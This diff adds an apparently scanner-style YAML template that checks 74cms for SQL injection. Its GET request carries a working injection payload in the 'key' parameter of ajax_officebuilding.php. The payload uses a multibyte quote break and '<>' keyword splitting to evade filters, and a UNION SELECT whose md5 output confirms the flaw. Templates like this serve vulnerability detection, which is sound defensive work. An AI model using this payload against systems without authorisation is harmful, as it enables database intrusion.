@@ -1,0 +1,20 @@
+id: 74cms-sqli-2
+info:
+    name: 74cms-sqli-2
+    author: xlens
+    severity: high
+    reference:
+        - https://www.uedbox.com/post/30019/
+    tags: xlens-seed,74cms-sqli-2
+variables:
+    rand: '{{rand_int(200000000,210000000)}}'
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/plus/ajax_officebuilding.php?act=key&key=錦%27%20a<>nd%201=2%20un<>ion%20sel<>ect%201,2,3,md5({{rand}}),5,6,7,8,9%23'
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - contains(body, to_string(md5(to_string(rand))))
